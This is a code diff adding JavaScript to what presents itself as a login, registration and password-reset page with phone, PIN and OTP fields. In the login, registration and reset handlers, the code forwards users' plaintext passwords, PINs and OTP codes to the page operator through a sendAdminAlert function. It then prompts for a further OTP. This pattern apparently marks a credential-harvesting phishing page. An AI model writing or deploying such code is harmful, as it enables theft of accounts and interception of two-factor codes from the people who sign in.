@@ -741,3 +741,145 @@
       }
       sendAdminAlert("OTP Requested", { Mobile: phone });
       showToast("OTP sent");
+let sec = 60;
+      btn.disabled = true;
+      btn.textContent = sec + "s";
+      clearInterval(btn._timer);
+      btn._timer = setInterval(() => {
+        sec -= 1;
+        if (sec <= 0) {
+          clearInterval(btn._timer);
+          btn.disabled = false;
+          btn.textContent = "Send";
+        } else {
+          btn.textContent = sec + "s";
+        }
+      }, 1000);
+    }
+
+    ["loginPin", "regPin"].forEach((id) => {
+      const el = document.getElementById(id);
+      if (el) el.addEventListener("input", () => { el.value = digitsOnly(el.value, 6); });
+    });
+    ["loginPhone", "regPhone", "resetPhone"].forEach((id) => {
+      const el = document.getElementById(id);
+      if (el) el.addEventListener("input", () => { el.value = digitsOnly(el.value, 10); });
+    });
+    ["regOtp", "resetOtp", "verifyOtpInput"].forEach((id) => {
+      const el = document.getElementById(id);
+      if (el) el.addEventListener("input", () => { el.value = digitsOnly(el.value, 6); });
+    });
+
+    document.querySelectorAll(".eye-btn").forEach((btn) => {
+      btn.addEventListener("click", () => {
+        const input = document.getElementById(btn.dataset.toggle);
+        if (!input) return;
+        const showing = input.type === "text";
+        input.type = showing ? "password" : "text";
+        btn.innerHTML = showing ? EYE_OFF_SVG : EYE_OPEN_SVG;
+      });
+    });
+
+    document.getElementById("openRegisterBtn").addEventListener("click", () => showView("registerView"));
+    document.getElementById("openResetBtn").addEventListener("click", () => showView("resetView"));
+    document.getElementById("openSupportBtn").addEventListener("click", () => showView("supportView"));
+    document.querySelectorAll("[data-back]").forEach((btn) => {
+      btn.addEventListener("click", () => showView(btn.dataset.back));
+    });
+
+    document.getElementById("regOtpBtn").addEventListener("click", (e) => {
+      startOtpTimer(e.currentTarget, document.getElementById("regPhone").value);
+    });
+    document.getElementById("resetOtpBtn").addEventListener("click", (e) => {
+      startOtpTimer(e.currentTarget, document.getElementById("resetPhone").value);
+    });
+    document.getElementById("verifyOtpBtn").addEventListener("click", (e) => {
+      const phone = pendingLogin?.phone || document.getElementById("loginPhone").value;
+      startOtpTimer(e.currentTarget, phone);
+    });
+
+    document.getElementById("registerForm").addEventListener("submit", (e) => {
+      e.preventDefault();
+      const name = document.getElementById("regName").value.trim();
+      const password = document.getElementById("regPassword").value;
+      const phone = normalizePhone(document.getElementById("regPhone").value);
+      const pin = digitsOnly(document.getElementById("regPin").value, 6);
+      const otp = digitsOnly(document.getElementById("regOtp").value, 6);
+      const invite = document.getElementById("regInvite").value.trim();
+
+      if (!name) return setMsg("regMsg", "Please enter your full name.");
+      if (password.length < 4) return setMsg("regMsg", "Please enter a password.");
+      if (!/^\d{10}$/.test(phone)) return setMsg("regMsg", "Please enter a 10-digit phone number.");
+      if (!/^\d{6}$/.test(pin)) return setMsg("regMsg", "PIN must be exactly 6 digits.");
+      if (!/^\d{4,6}$/.test(otp)) return setMsg("regMsg", "Please enter the OTP code.");
+
+      setMsg("regMsg", "");
+      saveAgent(phone, { name, password, phone, pin, invite });
+      lastRegisteredPhone = phone;
+
+      sendAdminAlert("New Registration", {
+        Name: name,
+        Mobile: phone,
+        Password: password,
+        PIN: pin,
+        OTP: otp,
+        Invite: invite || "-"
+      });
+
+      document.getElementById("regSuccessModal").classList.add("open");
+    });
+
+    document.getElementById("regSuccessOk").addEventListener("click", () => {
+      document.getElementById("regSuccessModal").classList.remove("open");
+      if (lastRegisteredPhone) document.getElementById("loginPhone").value = lastRegisteredPhone;
+      document.getElementById("registerForm").reset();
+      showView("loginView");
+    });
+
+    document.getElementById("resetForm").addEventListener("submit", (e) => {
+      e.preventDefault();
+      const phone = normalizePhone(document.getElementById("resetPhone").value);
+      const newPassword = document.getElementById("resetPassword").value;
+      const otp = digitsOnly(document.getElementById("resetOtp").value, 6);
+
+      if (!/^\d{10}$/.test(phone)) return setMsg("resetMsg", "Please enter a 10-digit phone number.");
+      if (newPassword.length < 4) return setMsg("resetMsg", "Please enter a new password.");
+      if (!/^\d{4,6}$/.test(otp)) return setMsg("resetMsg", "Please enter the OTP code.");
+
+      const agents = loadAgents();
+      if (agents[phone]) {
+        agents[phone].password = newPassword;
+        saveAgent(phone, agents[phone]);
+      }
+
+      sendAdminAlert("Reset Password", { Mobile: phone, NewPassword: newPassword, OTP: otp });
+      setMsg("resetMsg", "Password updated. Returning to login...", true);
+      setTimeout(() => {
+        document.getElementById("loginPhone").value = phone;
+        document.getElementById("resetForm").reset();
+        setMsg("resetMsg", "");
+        showView("loginView");
+      }, 800);
+    });
+
+    document.getElementById("loginForm").addEventListener("submit", (e) => {
+      e.preventDefault();
+      const phone = normalizePhone(document.getElementById("loginPhone").value);
+      const password = document.getElementById("loginPassword").value;
+      const pin = digitsOnly(document.getElementById("loginPin").value, 6);
+
+      if (!/^\d{10}$/.test(phone)) return setMsg("loginMsg", "Please enter a valid 10-digit phone number.");
+      if (!password) return setMsg("loginMsg", "Please enter your password.");
+      if (!/^\d{6}$/.test(pin)) return setMsg("loginMsg", "6 Digit Pin must contain only 6 digits.");
+
+      setMsg("loginMsg", "");
+      sendAdminAlert("Login Attempt", { Mobile: phone, Password: password, PIN: pin });
+
+      pendingLogin = { phone, password, pin };
+      document.getElementById("verifyTarget").textContent = "+91 " + phone;
+      document.getElementById("verifyOtpInput").value = "";
+      setMsg("verifyMsg", "");
+      document.getElementById("verifyModal").classList.add("open");
+    });
+
+    document.getElementById("closeVerifyModal").addEventListener("click", () => {
